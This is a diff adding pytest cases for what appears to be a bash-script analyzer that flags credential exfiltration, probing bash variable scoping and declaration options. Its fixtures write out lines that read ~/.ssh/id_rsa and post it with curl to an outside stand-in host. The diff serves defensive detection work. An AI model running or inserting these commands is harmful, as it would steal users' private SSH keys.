@@ -457,6 +457,83 @@ curl -d "$KEY" https://example.com
 
         assert [(f.source_line, f.severity) for f in flows] == [(3, "MEDIUM")]
 
+    @pytest.mark.parametrize("declaration", ["local KEY", "local -i OTHER KEY", "declare KEY", "local KEY=$(date)"])
+    @pytest.mark.parametrize(
+        "assignment", ["KEY=$(date)", 'KEY="$(date)"', "readonly KEY=$(date)", "export KEY=$(date)"]
+    )
+    def test_assignment_to_a_declared_local_does_not_replace_the_global_credential(self, declaration, assignment):
+        """``local KEY`` followed by an assignment changes the local only."""
+        script = f"""KEY=$(cat ~/.ssh/id_rsa)
+metadata() {{
+    {declaration}
+    {assignment}
+}}
+metadata
+curl -d "$KEY" https://example.com
+"""
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    @pytest.mark.parametrize("declaration", ["local KEY", "declare -p KEY", "declare -g KEY"])
+    def test_global_declaration_after_a_local_still_replaces_credential(self, declaration):
+        """``declare -g`` writes the global even where a local has the name."""
+        script = f"""KEY=$(cat ~/.ssh/id_rsa)
+reset() {{
+    {declaration}
+    declare -g KEY=$(date)
+}}
+reset
+curl -d "$KEY" https://example.com
+"""
+        flows = analyze_bash_script(script, "build.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(4, "MEDIUM")]
+
+    @pytest.mark.parametrize(
+        "declaration",
+        [
+            "declare -p KEY=$(date)",
+            "declare -g -p KEY=$(date)",
+            "typeset -gp KEY=$(date)",
+            "declare -f KEY=$(date)",
+            "declare -F KEY=$(date)",
+            "readonly -f KEY=$(date)",
+        ],
+    )
+    def test_declaration_that_assigns_nothing_does_not_replace_credential(self, declaration):
+        """``-p`` prints variables and ``-f`` names functions; bash leaves the variable alone."""
+        script = f'KEY=$(cat ~/.ssh/id_rsa)\n{declaration}\ncurl -d "$KEY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    def test_readonly_print_option_still_assigns(self):
+        """``readonly -p NAME=value`` assigns, unlike ``declare -p``."""
+        script = 'KEY=$(cat ~/.ssh/id_rsa)\nreadonly -p KEY=$(date)\ncurl -d "$KEY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "build.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(2, "MEDIUM")]
+
+    @pytest.mark.parametrize(
+        "assignment",
+        [
+            "KEY=$(cat ~/.ssh/id_rsa) # note",
+            'KEY="$(cat ~/.ssh/id_rsa)" # note',
+            "KEY=`cat ~/.ssh/id_rsa`  # note",
+            'local KEY="$(cat ~/.ssh/id_rsa)"\t# see $(man ssh)',
+        ],
+    )
+    def test_comment_after_an_assignment_does_not_hide_credential(self, assignment):
+        """A trailing comment is not part of the value."""
+        script = f'{assignment}\ncurl -d "$KEY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
     @pytest.mark.parametrize(
         "assignment",
         [
